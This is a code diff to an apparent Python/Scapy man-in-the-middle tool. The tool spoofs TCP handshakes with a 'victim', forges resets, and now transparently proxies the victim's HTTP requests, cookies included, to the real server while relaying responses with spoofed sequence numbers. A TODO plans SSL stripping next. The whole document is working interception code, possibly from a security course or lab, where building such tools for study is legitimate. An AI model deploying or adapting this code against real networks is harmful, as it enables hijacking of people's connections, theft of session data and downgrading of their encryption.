@@ -9,6 +9,7 @@ from scapy.packet import Packet, Raw
 from scapy.plist import PacketList
 from scapy.sendrecv import send, AsyncSniffer, sendp, sr, sr1
 from datastructures import *
+from packet_helper import *
 
 import socket, secrets
 
@@ -161,62 +162,55 @@ def handle_syn(pkt: Packet) -> None:
             print(f"Completed handshake with {victim}")
         else:
             print(f"Incorrect ack/seq numbers from {victim}, sending reset")
-            reset_pkt = (
-                IP(dst=victim.ip, src=server.ip)
-                / TCP(sport=server.port, dport=victim.port, seq=ack[TCP].ack, ack=0, flags="R")
-            )
-            send(reset_pkt, iface=iface)
+            send_reset(connection, iface)
             connections.pop(pair)
             return
 
 
-def handle_http(pkt: Packet, connection: Connection):
-    if not pkt.haslayer(TCP) or not pkt.haslayer(IP) or not pkt.haslayer(HTTPRequest):
-        print("Was requested to handle HTTP but packet did not have TCP/IP/HTTPRequest, ignoring...")
-        pkt.summary()
-        return
+def handle_http_request(pkt: Packet, connection: Connection):
+    print(f"Handling HTTP request: {connection}")
+    s = connection.server
+    v = connection.victim
 
-    ip_pkt = pkt[IP]
-    tcp_pkt = pkt[TCP]
+    # Send http to server
+    with socket.create_connection((s.ip, s.port)) as sock:
+        print(f"Created server connection (i.e. to {s})")
+        pkt.show()
 
-    if tcp_pkt.dport not in HTTP_PORTS:
-        print(f"Improper port from {connection.victim=}<->{connection.server=}")
-        return
+        # Send the whole HTTP request to the server
+        # Should ensure that the headers are the same, e.g. for if cookies are used
+        sock.sendall(pkt[HTTPRequest].original)
 
-    req = pkt[HTTPRequest]
+        response = b""
+        while True:
+            data = sock.recv(1024)
+            if not data:
+                break
 
-    if req.Method == b"GET":
-        print("Creating page....")
-        html = """
-            <html>
-                <p>Hello, from attacker >:)</p>
-            </html>
-            """
-        encoded = html.encode()
-        response = (
-            "HTTP/1.1 200 OK\r\n"
-            "Content-Type: text/html; charset=utf-8\r\n"
-            f"Content-Length: {len(encoded)}\r\n\r\n"
-        ).encode() + encoded
+            response += data
+
+        print(f"Received response:\"{response.decode()}\n\"\n\n Preparing to transmit to {v}")
 
         # Update seq and ack
-        connection.seq_to_victim = tcp_pkt.ack
-        connection.seq_from_victim = tcp_pkt.seq + len(bytes(tcp_pkt.payload))
+        connection.seq_to_victim = pkt[TCP].ack
+        connection.seq_from_victim = pkt[TCP].seq + len(bytes(pkt[TCP].payload))
 
-        print("Created response and updated ack/seq, now sending the very evil page")
-        send(
-            IP(src=connection.server.ip, dst=connection.victim.ip) /
-            TCP(sport=connection.server.port,
-                dport=connection.victim.port,
-                seq=connection.seq_to_victim,
-                ack=connection.seq_from_victim,
-                flags="PA"
-            ) /
+        # Send captured data to victim
+        response_pkt = (
+            IP(dst=v.ip, src=s.ip) /
+            TCP(dport=v.port, sport=s.port, seq=connection.seq_to_victim, ack=connection.seq_from_victim, flags="PA") /
             Raw(load=response)
         )
 
-        # Update for the next seq num
+        # Update for next packet
         connection.seq_to_victim += len(response)
+
+        send(response_pkt, verbose=True, iface=iface)
+        print("Response sent")
+
+
+def handle_http_response(pkt: Packet, connection: Connection):
+    raise Exception("Received response :)")
 
 
 def handle_sniffed_packet(pkt: Packet) -> None:
@@ -245,7 +239,19 @@ def handle_sniffed_packet(pkt: Packet) -> None:
         handle_syn(pkt)
         return
 
-    handle_http(pkt, connections[(victim, server)])
+    conn = connections.get((victim, server), None)
+    if not conn:
+        send(pkt, verbose=False, iface=iface)
+        return
+
+    if pkt.haslayer(HTTPRequest):
+        handle_http_request(pkt, conn)
+    elif pkt.haslayer(HTTPResponse):
+        handle_http_response(pkt, conn)
+    else:
+        print(f"Unsure what to do with packet {pkt}, ignoring it....")
+        pkt.show()
+        # send(pkt, verbose=False, iface=iface)
 
     # TODO: Continue with ssl stripping, e.g. with the previous code below
     # TODO: Remove demo code and clean up
@@ -292,6 +298,10 @@ def main():
     except KeyboardInterrupt:
         print("Stopping...")
         sniffer.stop()
+
+        print("Clearing connections...")
+        for conn in connections.values():
+            send_reset(conn, iface)
 
     # try:
     #     packets = listen_for_tcp_port_80()
